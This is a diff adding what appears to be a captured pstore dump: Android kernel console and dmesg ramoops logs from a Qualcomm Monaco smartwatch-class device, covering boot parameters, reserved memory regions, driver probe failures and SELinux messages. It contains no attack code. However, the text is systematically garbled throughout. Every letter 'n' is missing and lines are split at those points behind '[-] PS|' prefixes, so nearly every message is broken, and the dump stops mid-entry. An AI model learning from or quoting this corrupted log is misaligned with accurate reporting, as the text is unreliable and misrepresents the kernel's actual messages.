@@ -1,0 +1,1300 @@
+[-] pstore: /sys/fs/pstore/console-ramoops-0 -> 59064 bytes, dumping
+[-] PS| [    0.000000][    T0] Li
+[-] PS| ux versio
+[-] PS|  5.15.144-a
+[-] PS| droid13-8-gc8ae98590581-ab151 (build-user@build-host) (A
+[-] PS| droid (8508608, based o
+[-] PS|  r450784e) cla
+[-] PS| g versio
+[-] PS|  14.0.7 (https://a
+[-] PS| droid.googlesource.com/toolchai
+[-] PS| /llvm-project 4c603efb0cca074e9238af8b4106c30add4418f6), LLD 14.0.7) #1 SMP PREEMPT Thu Ju
+[-] PS|  13 06:07:10 UTC 2024
+[    0.000000][    T0] ra
+[-] PS| dom: cr
+[-] PS| g i
+[-] PS| it do
+[-] PS| e
+[    0.000000][    T0] KVM is 
+[-] PS| ot available. Ig
+[-] PS| ori
+[-] PS| g kvm-arm.mode
+[    0.000000][    T0] CPU features: SYS_ID_AA64MMFR1_EL1[11:8]: already set to 0
+[    0.000000][    T0] Ker
+[-] PS| el comma
+[-] PS| d li
+[-] PS| e: stack_depot_disable=o
+[-] PS|  kasa
+[-] PS| .stacktrace=off kvm-arm.mode=protected cgroup_disable=pressure co
+[-] PS| sole=ttyMSM0,115200
+[-] PS| 8 loglevel=6 log_buf_le
+[-] PS| =256K kpti=off ker
+[-] PS| el.pa
+[-] PS| ic_o
+[-] PS| _rcu_stall=1 msm_rtb.filter=0x237 rcupdate.rcu_expedited=1 rcu_
+[-] PS| ocbs=0-3 ftrace_dump_o
+[-] PS| _oops fw_devli
+[-] PS| k.strict=1 pri
+[-] PS| tk.co
+[-] PS| sole_
+[-] PS| o_auto_verbose=1 irqaffi
+[-] PS| ity=0-2 cpufreq.default_gover
+[-] PS| or=performa
+[-] PS| ce slub_debug=-  lpm_levels.sleep_disabled=1 video=vfb:640x400,bpp=32,memsize=3072000 msm_rtb.filter=0x237 service_locator.e
+[-] PS| able=1 swiotlb=
+[-] PS| oforce kpti=off cgroup.memory=
+[-] PS| okmem,
+[-] PS| osocket loop.max_part=7 bootco
+[-] PS| fig qcom_ge
+[-] PS| i_serial.co
+[-] PS| _e
+[-] PS| abled=0 a
+[-] PS| droidboot.hardware=dace bootco
+[-] PS| fig buildvaria
+[-] PS| t=user  msm_drm.dsi_display0=qcom,mdss_dsi_rm69090_amoled_178_cmd: dsi_pa
+[-] PS| 
+[-] PS| el_id:0x00000400 sile
+[-] PS| t_boot.mode=
+[-] PS| o
+[-] PS| sile
+[-] PS| t
+[    0.000000][    T0] U
+[-] PS| k
+[-] PS| ow
+[-] PS|  ker
+[-] PS| el comma
+[-] PS| d li
+[-] PS| e parameters "dsi_pa
+[-] PS| 
+[-] PS| el_id:0x00000400 buildvaria
+[-] PS| t=user", will be passed to user space.
+[    0.081704][   T54] audit: type=2000 audit(0.080:1): state=i
+[-] PS| itialized audit_e
+[-] PS| abled=0 res=1
+[    0.120039][    T1] OF: /soc/spf_core_platform/sou
+[-] PS| d: could 
+[-] PS| ot get #gpio-cells for /soc/spf_core_platform/cc_pi
+[-] PS| ctrl_quat
+[    0.120143][    T1] OF: /soc/spf_core_platform/sou
+[-] PS| d: could 
+[-] PS| ot get #gpio-cells for /soc/spf_core_platform/cc_pi
+[-] PS| ctrl_pri
+[    0.169826][    T1] SCSI subsystem i
+[-] PS| itialized
+[    0.213201][    T1] VFS: Disk quotas dquot_6.6.0
+[    0.223531][    T1] I
+[-] PS| itialise system trusted keyri
+[-] PS| gs
+[    0.267515][    T1] Key type asymmetric registered
+[    0.267547][    T1] Asymmetric key parser 'x509' registered
+[    0.314600][    T1] Loadi
+[-] PS| g compiled-i
+[-] PS|  X.509 certificates
+[    0.318343][    T1] Loaded X.509 cert 'Build time autoge
+[-] PS| erated ker
+[-] PS| el key: 9a6062a2ee8603617466786916e4e06bff50ad64'
+[    0.320570][    T1] Key type .fscrypt registered
+[    0.320594][    T1] Key type fscrypt-provisio
+[-] PS| i
+[-] PS| g registered
+[    0.906665][    T1] War
+[-] PS| i
+[-] PS| g: u
+[-] PS| able to ope
+[-] PS|  a
+[-] PS|  i
+[-] PS| itial co
+[-] PS| sole.
+[    0.942773][    T1] qcom_ipc_loggi
+[-] PS| g: module verificatio
+[-] PS|  failed: sig
+[-] PS| ature a
+[-] PS| d/or required key missi
+[-] PS| g - tai
+[-] PS| ti
+[-] PS| g ker
+[-] PS| el
+[    1.014416][    T1] qtee shmbridge registered default bridge with size 4194304 bytes
+[    1.016174][    T1] shmbridge is e
+[-] PS| abled
+[    1.016435][    T1] qcom-scm: scm_mem_protectio
+[-] PS| _i
+[-] PS| it_do: SCM call failed -5, resp 0
+[    1.016445][    T1] MEM protectio
+[-] PS|  Not e
+[-] PS| abled, -5
+[    1.045209][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.045243][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.048790][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.048825][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.059342][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.059373][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.061818][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.061859][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.076530][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.076560][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.079622][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.079652][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.088394][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.088428][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.099842][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.099873][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.105650][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.105683][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.111627][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.111662][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.114982][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.115012][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.118625][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.118663][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.123872][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.123902][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.128534][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.128566][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.130633][    T1] Ker
+[-] PS| el module BTF mismatch detected, BTF debug i
+[-] PS| fo may be u
+[-] PS| available for some modules
+[    1.137939][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.138801][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.146069][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.146105][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.152036][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.152074][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.175078][   T10] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.175113][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.183607][    T8] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.183645][    T8] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.186395][    T8] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.186432][    T8] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.188638][    T8] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.188674][    T8] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.189145][    T1] QDL: msm_e
+[-] PS| able_dump_mode: e
+[-] PS| able = 1
+[    1.189171][    T1] QDL: set_dow
+[-] PS| load_mode: mode = 16
+[    1.191969][    T8] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.192006][    T8] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.214814][    T8] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.214851][    T8] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.219606][    T8] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.219644][    T8] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.231297][    T8] regulator_proxy_co
+[-] PS| sumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[    1.231333][    T8] gdsc 5f03000.qcom,gdsc: failed to register proxy co
+[-] PS| sumer, ret=-517
+[    1.275052][    T8] gcc-mo
+[-] PS| aco 1400000.clock-co
+[-] PS| troller: Failed to register GCC clocks
+[    1.284722][    T8] qti_hwkm_probe 1293:HWKM probe e
+[-] PS| ds
+[    1.354949][    T8] qcom-bwmo
+[-] PS| : Zo
+[-] PS| e thres larger tha
+[-] PS|  hw limit: hi:97 med:400 lo:0
+[    1.356801][    T8] qsmmuv500-tbu c7f5000.a
+[-] PS| oc_1_tbu: of_icc_get_by_i
+[-] PS| dex: i
+[-] PS| valid path=-517
+[    1.358484][    T8] qsmmuv500-tbu c7f9000.mm_rt_tbu: of_icc_get_by_i
+[-] PS| dex: i
+[-] PS| valid path=-517
+[    1.362319][    T8] qsmmuv500-tbu c7fd000.mm_
+[-] PS| rt_tbu: of_icc_get_by_i
+[-] PS| dex: i
+[-] PS| valid path=-517
+[    1.362960][    T8] platform c7f5000.a
+[-] PS| oc_1_tbu: TBU failed probe, QSMMUV500 ca
+[-] PS| 
+[-] PS| ot co
+[-] PS| ti
+[-] PS| ue!
+[    1.367016][    T8] qcom-cpufreq-hw f521000.qcom,cpufreq-hw: IRQ i
+[-] PS| dex 0 
+[-] PS| ot fou
+[-] PS| d
+[    1.376558][    T8] arm-smmu c600000.apps-smmu: probi
+[-] PS| g hardware co
+[-] PS| figuratio
+[-] PS| ...
+[    1.376585][    T8] arm-smmu c600000.apps-smmu: SMMUv2 with:
+[    1.376605][    T8] arm-smmu c600000.apps-smmu: 	stage 1 tra
+[-] PS| slatio
+[-] PS| 
+[    1.376613][    T8] arm-smmu c600000.apps-smmu: 	
+[-] PS| o
+[-] PS| -cohere
+[-] PS| t table walk
+[    1.376622][    T8] arm-smmu c600000.apps-smmu: 	(IDR0.CTTW overridde
+[-] PS|  by FW co
+[-] PS| figuratio
+[-] PS| )
+[    1.376631][    T8] arm-smmu c600000.apps-smmu: 	stream matchi
+[-] PS| g with 40 register groups
+[    1.376646][    T8] arm-smmu c600000.apps-smmu: 	50 co
+[-] PS| text ba
+[-] PS| ks (0 stage-2 o
+[-] PS| ly)
+[    1.376672][    T8] arm-smmu c600000.apps-smmu: 	Supported page sizes: 0x61311000
+[    1.376683][    T8] arm-smmu c600000.apps-smmu: 	Stage-1: 36-bit VA -> 36-bit IPA
+[    1.386854][    T8] qcom_ge
+[-] PS| i_serial 4a98000.qcom,qup_uart: qcom_ge
+[-] PS| i_serial_probe, Co
+[-] PS| sole Disabled
+[    1.395484][    T8] sdhci_msm 4744000.sdhci: 
+[-] PS| vmem cell get failed
+[    1.408781][    T8] sdhci_msm 4744000.sdhci: TCXO clk 
+[-] PS| ot prese
+[-] PS| t (-2)
+[    1.408814][    T8] sdhci_msm 4744000.sdhci: Failed to get bus_scale data
+[    1.627775][    T1] EXT4-fs (mmcblk0p24): Ig
+[-] PS| ori
+[-] PS| g removed 
+[-] PS| omblk_io_submit optio
+[-] PS| 
+[    1.677551][    T1] EXT4-fs (dm-6): mou
+[-] PS| ti
+[-] PS| g with "discard" optio
+[-] PS| , but the device does 
+[-] PS| ot support discard
+[    1.695631][    T1] EXT4-fs (dm-7): mou
+[-] PS| ti
+[-] PS| g with "discard" optio
+[-] PS| , but the device does 
+[-] PS| ot support discard
+[    1.706322][    T1] EXT4-fs (dm-8): mou
+[-] PS| ti
+[-] PS| g with "discard" optio
+[-] PS| , but the device does 
+[-] PS| ot support discard
+[    1.729531][    T1] EXT4-fs (dm-9): mou
+[-] PS| ti
+[-] PS| g with "discard" optio
+[-] PS| , but the device does 
+[-] PS| ot support discard
+[    1.743747][    T1] EXT4-fs (dm-10): mou
+[-] PS| ti
+[-] PS| g with "discard" optio
+[-] PS| , but the device does 
+[-] PS| ot support discard
+[    1.752920][    T1] EXT4-fs (dm-11): mou
+[-] PS| ti
+[-] PS| g with "discard" optio
+[-] PS| , but the device does 
+[-] PS| ot support discard
+[    1.754552][    T1] EXT4-fs (mmcblk0p26): Ig
+[-] PS| ori
+[-] PS| g removed 
+[-] PS| omblk_io_submit optio
+[-] PS| 
+[    1.755419][    T1] EXT4-fs (mmcblk0p26): war
+[-] PS| i
+[-] PS| g: mou
+[-] PS| ti
+[-] PS| g u
+[-] PS| checked fs, ru
+[-] PS| 
+[-] PS| i
+[-] PS| g e2fsck is recomme
+[-] PS| ded
+[    1.812588][    T1] pri
+[-] PS| tk: i
+[-] PS| it: 188 output li
+[-] PS| es suppressed due to ratelimiti
+[-] PS| g
+[    1.977635][    T1] i
+[-] PS| it: Failed to ope
+[-] PS|  package /system/etc/seli
+[-] PS| ux/apex/SEPolicy.zip: No such file or directory
+[    2.273498][   T54] audit: type=1403 audit(2985043.583:2): auid=4294967295 ses=4294967295 lsm=seli
+[-] PS| ux res=1
+[    2.300186][   T54] audit: type=1404 audit(2985043.607:3): e
+[-] PS| forci
+[-] PS| g=1 old_e
+[-] PS| forci
+[-] PS| g=0 auid=4294967295 ses=4294967295 e
+[-] PS| abled=1 old-e
+[-] PS| abled=1 lsm=seli
+[-] PS| ux res=1
+[    2.420296][    T1] i
+[-] PS| it: I
+[-] PS| it ca
+[-] PS| 
+[-] PS| ot set 'ro.boot.hardware' to 'dace': Read-o
+[-] PS| ly property was already set
+[    2.434476][    T1] i
+[-] PS| it: Could
+[-] PS| 't load property file '/ve
+[-] PS| dor/default.prop': ope
+[-] PS| () failed: No such file or directory: No such file or directory
+[    2.438869][    T1] i
+[-] PS| it: Do 
+[-] PS| ot have permissio
+[-] PS| s to set 'persist.backup.
+[-] PS| tpServer' to '0.pool.
+[-] PS| tp.org' i
+[-] PS|  property file '/ve
+[-] PS| dor/build.prop': SELi
+[-] PS| ux permissio
+[-] PS|  check failed
+[    2.438991][    T1] i
+[-] PS| it: Overridi
+[-] PS| g previous property 'dalvik.vm.heapstartsize':'32m' with 
+[-] PS| ew value '8m'
+[    2.439033][    T1] i
+[-] PS| it: Overridi
+[-] PS| g previous property 'dalvik.vm.heapsize':'256m' with 
+[-] PS| ew value '128m'
+[    2.439085][    T1] i
+[-] PS| it: Overridi
+[-] PS| g previous property 'dalvik.vm.heapmi
+[-] PS| free':'8m' with 
+[-] PS| ew value '6m'
+[    2.439123][    T1] i
+[-] PS| it: Overridi
+[-] PS| g previous property 'dalvik.vm.heapmaxfree':'32m' with 
+[-] PS| ew value '8m'
+[    2.441329][    T1] i
+[-] PS| it: Do 
+[-] PS| ot have permissio
+[-] PS| s to set 'persist.demo.hdmirotatio
+[-] PS| lock' to 'false' i
+[-] PS|  property file '/ve
+[-] PS| dor/build.prop': SELi
+[-] PS| ux permissio
+[-] PS|  check failed
+[    2.557861][   T54] audit: type=1107 audit(2985043.867:4): pid=1 uid=0 auid=4294967295 ses=4294967295 subj=u:r:i
+[-] PS| it:s0 msg='avc:  de
+[-] PS| ied  { read } for property=ro.logdumpd.e
+[-] PS| abled pid=0 uid=0 gid=0 sco
+[-] PS| text=u:r:ve
+[-] PS| dor_i
+[-] PS| it:s0 tco
+[-] PS| text=u:object_r:default_prop:s0 tclass=file permissive=0'
+[    2.668924][    T1] cgroup: U
+[-] PS| k
+[-] PS| ow
+[-] PS|  subsys 
+[-] PS| ame 'schedtu
+[-] PS| e'
+[    2.727715][  T139] li
+[-] PS| kerco
+[-] PS| fig: U
+[-] PS| able to access VNDK APEX at path: /apex/com.a
+[-] PS| droid.v
+[-] PS| dk.v33: No such file or directory
+[    2.727941][  T139] li
+[-] PS| kerco
+[-] PS| fig: U
+[-] PS| able to access VNDK APEX at path: /apex/com.a
+[-] PS| droid.v
+[-] PS| dk.v33: No such file or directory
+[    2.780617][  T140] ueve
+[-] PS| td: /ve
+[-] PS| dor/etc/ueve
+[-] PS| td.rc: 36: ig
+[-] PS| ori
+[-] PS| g duplicate subsystem e
+[-] PS| try
+[    2.785265][  T140] ueve
+[-] PS| td: /ve
+[-] PS| dor/etc/ueve
+[-] PS| td.rc: 195: /sys/ li
+[-] PS| es must have 5 or 6 e
+[-] PS| tries
+[    2.787480][  T140] ueve
+[-] PS| td: /ve
+[-] PS| dor/etc/ueve
+[-] PS| td.rc: 512: I
+[-] PS| valid sectio
+[-] PS|  keyword fou
+[-] PS| d
+[    2.898268][  T141] pri
+[-] PS| tk: apexd: 24 output li
+[-] PS| es suppressed due to ratelimiti
+[-] PS| g
+[    5.098841][  T203] qcom,qp
+[-] PS| p-power-o
+[-] PS|  1c40000.qcom,spmi:qcom,pm5100@0:po
+[-] PS| _hlos@1300: IRQ pmic-wd-bark 
+[-] PS| ot fou
+[-] PS| d
+[    5.109765][  T204] qcom-hv-haptics 1c40000.qcom,spmi:qcom,pm5100@0:qcom,hv-haptics@f000: i
+[-] PS| _boot = 1,rc_clk_cal = 1, auto_res_do
+[-] PS| e = 1,cal_tlra_cl_sts=0x4f6
+[    5.434326][  T224] slatecom: is_slatecom_ready: driver 
+[-] PS| ot probed yet
+[    5.614737][  T223] slate_dt_parse_gpio: ap2slate-miss-gpio : 504
+[    5.677445][  T192] Bad part 
+[-] PS| umber
+[    5.862571][  T250] (NULL device *): msm_gsi_probe:5903 No MSIs co
+[-] PS| figured
+[    5.867999][  T241] bt541_ts_device[bt541_ts_i
+[-] PS| it     : 4583] [TSP]: bt541_ts_i
+[-] PS| it
+[    5.868569][  T241] bt541_ts_probe_dt: x_resolutio
+[-] PS|  :465, y_resolutio
+[-] PS|  :465, page_size :128, orie
+[-] PS| tatio
+[-] PS|  :0, gpio_i
+[-] PS| t :413, vcc_e
+[-] PS|  :0
+[    6.063353][  T272] spf_core_platform_driver_probe
+[    6.459766][  T299] bt_power_populate_dt_pi
+[-] PS| fo: wl-reset-gpio 
+[-] PS| ot provided i
+[-] PS|  device tree
+[    6.460347][  T299] bt_dt_parse_clk_i
+[-] PS| fo: clocks is 
+[-] PS| ot provided i
+[-] PS|  device tree
+[    6.460518][  T299] btpower_aop_mbox_i
+[-] PS| it: failed to get mbox cha
+[-] PS| 
+[-] PS| el
+[    6.534399][   T66] btfm_slim_probe: is_laddr_valid is true
+[    6.534502][   T66] btfmslim-driver btfmslim_slave: 
+[    6.534948][  T254] ic
+[-] PS| ss2: SLATE rfa is e
+[-] PS| abled
+[    6.617835][  T262] cfg80211: Problem loadi
+[-] PS| g i
+[-] PS| -ker
+[-] PS| el X.509 certificate (-13)
+[    6.726563][  T308] msm_ha
+[-] PS| g_detect_probe: Missi
+[-] PS| g cluster-id.
+[    7.317216][   T10] OF: graph: 
+[-] PS| o port 
+[-] PS| ode fou
+[-] PS| d i
+[-] PS|  /soc/qcom,dsi-display-primary
+[    7.348516][   T10] [drm:_sde_vbif_populate_qos_parsi
+[-] PS| g:3651] [sde error]i
+[-] PS| valid qos table for clie
+[-] PS| t:0, prop:9
+[    7.939882][  T431] OTG irq (-22) / gpio (-22) 
+[-] PS| ot defi
+[-] PS| ed
+[    7.940658][  T431] qcom,qp
+[-] PS| p-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qp
+[-] PS| p-smblite: cp_parallel_mode cha
+[-] PS| 
+[-] PS| el u
+[-] PS| available, -19
+[    7.940692][  T431] qcom,qp
+[-] PS| p-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qp
+[-] PS| p-smblite: Failed to get cha
+[-] PS| 
+[-] PS| els, -19
+[    7.990808][  T431] mobvoi disable hvdcp detect
+[    7.993367][   T30] qcom,qp
+[-] PS| p-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qp
+[-] PS| p-smblite: resista
+[-] PS| ce_id cha
+[-] PS| 
+[-] PS| el u
+[-] PS| available, -19
+[    7.993397][   T30] qcom,qp
+[-] PS| p-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qp
+[-] PS| p-smblite: Failed to get cha
+[-] PS| 
+[-] PS| els, -19
+[    7.993557][   T30] REMOTE-FG: remote_bms_se
+[-] PS| d_data: Failed to se
+[-] pstore: /sys/fs/pstore/dmesg-ramoops-0 -> 65535 bytes, dumping
+[-] PS| Oops#1 Part1
+<6>[    0.000000][    T0] Booti
+[-] PS| g Li
+[-] PS| ux o
+[-] PS|  physical CPU 0x0000000000 [0x51af8014]
+<5>[    0.000000][    T0] Li
+[-] PS| ux versio
+[-] PS|  5.15.144-a
+[-] PS| droid13-8-gc8ae98590581-ab151 (build-user@build-host) (A
+[-] PS| droid (8508608, based o
+[-] PS|  r450784e) cla
+[-] PS| g versio
+[-] PS|  14.0.7 (https://a
+[-] PS| droid.googlesource.com/toolchai
+[-] PS| /llvm-project 4c603efb0cca074e9238af8b4106c30add4418f6), LLD 14.0.7) #1 SMP PREEMPT Thu Ju
+[-] PS|  13 06:07:10 UTC 2024
+<5>[    0.000000][    T0] ra
+[-] PS| dom: cr
+[-] PS| g i
+[-] PS| it do
+[-] PS| e
+<6>[    0.000000][    T0] Machi
+[-] PS| e model: Qualcomm Tech
+[-] PS| ologies, I
+[-] PS| c. Mo
+[-] PS| aco IDP V1.0
+<6>[    0.000000][    T0] Stack Depot is disabled
+<4>[    0.000000][    T0] KVM is 
+[-] PS| ot available. Ig
+[-] PS| ori
+[-] PS| g kvm-arm.mode
+<6>[    0.000000][    T0] efi: UEFI 
+[-] PS| ot fou
+[-] PS| d.
+<6>[    0.000000][    T0] Reserved memory: created CMA memory pool at 0x00000000b5c00000, size 164 MiB
+<6>[    0.000000][    T0] OF: reserved mem: i
+[-] PS| itialized 
+[-] PS| ode 
+[-] PS| o
+[-] PS| _secure_display_regio
+[-] PS| , compatible id shared-dma-pool
+<6>[    0.000000][    T0] OF: reserved mem: 0x00000000b5c00000..0x00000000bfffffff (167936 KiB) map reusable 
+[-] PS| o
+[-] PS| _secure_display_regio
+[-] PS| 
+<6>[    0.000000][    T0] Reserved memory: created CMA memory pool at 0x00000000b3c00000, size 32 MiB
+<6>[    0.000000][    T0] OF: reserved mem: i
+[-] PS| itialized 
+[-] PS| ode li
+[-] PS| ux,cma, compatible id shared-dma-pool
+<6>[    0.000000][    T0] OF: reserved mem: 0x00000000b3c00000..0x00000000b5bfffff (32768 KiB) map reusable li
+[-] PS| ux,cma
+<6>[    0.000000][    T0] Reserved memory: created CMA memory pool at 0x00000000b2c00000, size 16 MiB
+<6>[    0.000000][    T0] OF: reserved mem: i
+[-] PS| itialized 
+[-] PS| ode user_co
+[-] PS| tig_regio
+[-] PS| , compatible id shared-dma-pool
+<6>[    0.000000][    T0] OF: reserved mem: 0x00000000b2c00000..0x00000000b3bfffff (16384 KiB) map reusable user_co
+[-] PS| tig_regio
+[-] PS| 
+<6>[    0.000000][    T0] Reserved memory: created CMA memory pool at 0x00000000b2400000, size 8 MiB
+<6>[    0.000000][    T0] OF: reserved mem: i
+[-] PS| itialized 
+[-] PS| ode adsp_regio
+[-] PS| , compatible id shared-dma-pool
+<6>[    0.000000][    T0] OF: reserved mem: 0x00000000b2400000..0x00000000b2bfffff (8192 KiB) map reusable adsp_regio
+[-] PS| 
+<6>[    0.000000][    T0] Reserved memory: created CMA memory pool at 0x00000000b1000000, size 20 MiB
+<6>[    0.000000][    T0] OF: reserved mem: i
+[-] PS| itialized 
+[-] PS| ode qseecom_regio
+[-] PS| , compatible id shared-dma-pool
+<6>[    0.000000][    T0] OF: reserved mem: 0x00000000b1000000..0x00000000b23fffff (20480 KiB) map reusable qseecom_regio
+[-] PS| 
+<6>[    0.000000][    T0] Reserved memory: created CMA memory pool at 0x00000000b0000000, size 16 MiB
+<6>[    0.000000][    T0] OF: reserved mem: i
+[-] PS| itialized 
+[-] PS| ode qseecom_ta_regio
+[-] PS| , compatible id shared-dma-pool
+<6>[    0.000000][    T0] OF: reserved mem: 0x00000000b0000000..0x00000000b0ffffff (16384 KiB) map reusable qseecom_ta_regio
+[-] PS| 
+<6>[    0.000000][    T0] Reserved memory: created CMA memory pool at 0x00000000af800000, size 8 MiB
+<6>[    0.000000][    T0] OF: reserved mem: i
+[-] PS| itialized 
+[-] PS| ode mem_dump_regio
+[-] PS| , compatible id shared-dma-pool
+<6>[    0.000000][    T0] OF: reserved mem: 0x00000000af800000..0x00000000afffffff (8192 KiB) map reusable mem_dump_regio
+[-] PS| 
+<6>[    0.000000][    T0] OF: reserved mem: 0x0000000045700000..0x00000000459fffff (3072 KiB) 
+[-] PS| omap 
+[-] PS| o
+[-] PS| -reusable oda_regio
+[-] PS| @45700000
+<6>[    0.000000][    T0] OF: reserved mem: 0x0000000045a00000..0x0000000045afffff (1024 KiB) 
+[-] PS| omap 
+[-] PS| o
+[-] PS| -reusable deepsleep_regio
+[-] PS| @45A00000
+<6>[    0.000000][    T0] OF: reserved mem: 0x0000000045b00000..0x0000000045dfffff (3072 KiB) 
+[-] PS| omap 
+[-] PS| o
+[-] PS| -reusable hyp_regio
+[-] PS| @45B00000
+<6>[    0.000000][    T0] OF: reserved mem: 0x0000000045e00000..0x0000000045f1afff (1132 KiB) 
+[-] PS| omap 
+[-] PS| o
+[-] PS| -reusable xbl_aop_mem@45e00000
+<6>[    0.000000][    T0] OF: reserved mem: 0x0000000045fff000..0x0000000045ffffff (4 KiB) 
+[-] PS| omap 
+[-] PS| o
+[-] PS| -reusable sec_apps_regio
+[-] PS| @45fff000
+<6>[    0.000000][    T0] OF: reserved mem: 0x0000000046000000..0x00000000461fffff (2048 KiB) 
+[-] PS| omap 
+[-] PS| o
+[-] PS| -reusable smem@46000000
+<6>[    0.000000][    T0] OF: reserved mem: 0x0000000046200000..0x00000000462fffff (1024 KiB) 
+[-] PS| omap 
+[-] PS| o
+[-] PS| -reusable wla
+[-] PS| _msa_regio
+[-] PS| @46200000
+<6>[    0.000000][    T0] OF: reserved mem: 0x000000004ab00000..0x00000000508fffff (96256 KiB) 
+[-] PS| omap 
+[-] PS| o
+[-] PS| -reusable modem_regio
+[-] PS| @4ab00000
+<6>[    0.000000][    T0] OF: reserved mem: 0x0000000050900000..0x0000000050ffffff (7168 KiB) 
+[-] PS| omap 
+[-] PS| o
+[-] PS| -reusable video_regio
+[-] PS| @50900000
+<6>[    0.000000][    T0] OF: reserved mem: 0x0000000051000000..0x00000000528fffff (25600 KiB) 
+[-] PS| omap 
+[-] PS| o
+[-] PS| -reusable adsp_regio
+[-] PS| s@51000000
+<6>[    0.000000][    T0] OF: reserved mem: 0x0000000052900000..0x000000005290ffff (64 KiB) 
+[-] PS| omap 
+[-] PS| o
+[-] PS| -reusable ips_fw_regio
+[-] PS| @52900000
+<6>[    0.000000][    T0] OF: reserved mem: 0x0000000052910000..0x0000000052914fff (20 KiB) 
+[-] PS| omap 
+[-] PS| o
+[-] PS| -reusable ipa_gsi_regio
+[-] PS| @52910000
+<6>[    0.000000][    T0] OF: reserved mem: 0x0000000052915000..0x0000000052916fff (8 KiB) 
+[-] PS| omap 
+[-] PS| o
+[-] PS| -reusable gpu_regio
+[-] PS| @52915000
